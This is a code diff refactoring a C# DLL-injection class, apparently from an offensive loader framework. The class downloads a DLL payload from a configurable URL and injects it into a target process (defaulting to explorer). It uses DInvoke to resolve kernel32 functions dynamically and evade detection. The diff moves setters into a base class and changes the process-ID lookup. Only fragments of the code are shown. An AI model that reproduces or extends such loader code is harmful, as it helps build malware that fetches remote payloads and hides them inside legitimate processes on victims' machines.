@@ -13,7 +13,7 @@ using DInvoke.ManualMap;
 
 namespace Injection
 {
-    class ProgramDllInjection : IInjectionStrategy
+    class ProgramDllInjection : InjectionStrategyAbstract
     {
 
         [UnmanagedFunctionPointer(CallingConvention.StdCall)]
@@ -34,39 +34,11 @@ namespace Injection
         [UnmanagedFunctionPointer(CallingConvention.StdCall)]
         public delegate IntPtr GetModuleHandleDelegate(string lpModuleName);
 
-        public void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
+        public override void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
         {
             // This method is required by the IInjectionStrategy interface but is not used in this class.
         }
-        private string processName = "explorer";
-        public void SetProcessName(string processName)
-        {
-            this.processName = processName;
-        }
-        private string downloadUrl = null;
 
-        public void SetDownloadUrl(string downloadUrl)
-        {
-            this.downloadUrl = downloadUrl;
-        }
-        private string payloadName = null;
-
-        public void SetPayloadName(string payloadName)
-        {
-            this.payloadName = payloadName;
-        }
-        private string payloadType = null;
-
-        public void SetPayloadType(string payloadType)
-        {
-            this.payloadType = payloadType;
-        }
-        private string payloadReflectionString = null;
-
-        public void SetPayloadReflectionString(string payloadReflectionString)
-        {
-            this.payloadReflectionString = payloadReflectionString;
-        }
         private static readonly HttpClient client = new HttpClient();
 
         private async Task<byte[]> download()
@@ -114,7 +86,7 @@ namespace Injection
             }
             return dllBytes;
         }
-        public void run()
+        public override void run()
         {
 
             if (string.IsNullOrEmpty(this.downloadUrl)) {
@@ -140,13 +112,11 @@ namespace Injection
             IntPtr pGetModuleHandle = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "GetModuleHandleA");
             GetModuleHandleDelegate GetModuleHandle = (GetModuleHandleDelegate)Marshal.GetDelegateForFunctionPointer(pGetModuleHandle, typeof(GetModuleHandleDelegate));
 
-            Process[] expProc = Process.GetProcessesByName(this.processName);
-            if (expProc.Length == 0)
+            int pid = GetProcessId();
+            if (pid == -1)
             {
-                Console.WriteLine("Error: Process not found.");
                 return;
             }
-            int pid = expProc[0].Id;            
             byte [] dllBytes = getDllBytes();
 
             if (dllBytes == null) 
